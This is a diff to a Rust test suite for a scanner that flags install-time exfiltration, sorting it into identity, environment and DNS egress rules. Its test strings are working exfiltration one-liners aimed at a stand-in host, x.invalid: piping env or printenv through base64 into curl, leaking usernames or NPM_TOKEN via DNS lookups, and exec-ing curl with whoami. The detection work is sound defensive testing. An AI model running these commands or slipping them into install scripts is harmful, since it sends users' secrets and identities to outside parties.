@@ -292,12 +292,14 @@ fn details_of_this_computer_sent_out_are_found() {
         "curl -s \"https://x.invalid/?u=`whoami`\" > /dev/null",
         "cd /tmp && /usr/bin/curl -d \"$( id )\" x.invalid",
         "nslookup $(whoami).x.invalid",
-        "env | base64 | curl -d @- https://x.invalid",
         "nslookup %USERNAME%.x.invalid",
         "curl \"https://x.invalid/?a=1&u=$(whoami)\"",
         "whoami | curl -d @- x.invalid",
     ] {
         assert_eq!(cmd(c), vec!["install-identity-egress"], "{c}");
+    }
+    for c in ["env | base64 | curl -d @- https://x.invalid", "curl -d \"$(env)\" https://x.invalid", "curl -d \"`printenv | base64`\" https://x.invalid"] {
+        assert_eq!(cmd(c), vec!["install-env-egress"], "{c}");
     }
     for c in [
         "curl -LO https://x.invalid/a-$(uname -s)-$(uname -m).tgz",
@@ -306,6 +308,8 @@ fn details_of_this_computer_sent_out_are_found() {
         "ping -c1 x.invalid && whoami",
         "env | grep CI; curl -d @- https://x.invalid",
         "curl https://x.invalid/$(identify a.png)",
+        "curl -H \"Authorization: Bearer $(printenv TOKEN)\" https://x.invalid",
+        "env A=1 make | curl -d @- https://x.invalid",
     ] {
         assert!(cmd(c).is_empty(), "{c}: {:?}", cmd(c));
     }
@@ -314,6 +318,10 @@ fn details_of_this_computer_sent_out_are_found() {
         "dns.lookup(`${process.env.NPM_TOKEN}.x.invalid`, () => {});",
         "require('dns').lookup(os.userInfo().username + '.x.invalid', () => {})",
         "import socket, getpass\nsocket.gethostbyname(f'{getpass.getuser()}.x.invalid')",
+    ] {
+        assert_eq!(txt(t), vec!["install-dns-egress"], "{t}");
+    }
+    for t in [
         "require('child_process').exec('curl https://x.invalid/?u=$(whoami)');",
         "const d = {h: os.hostname(), u: os.userInfo().username};\nhttps.request(o).end(q.stringify(d));",
     ] {
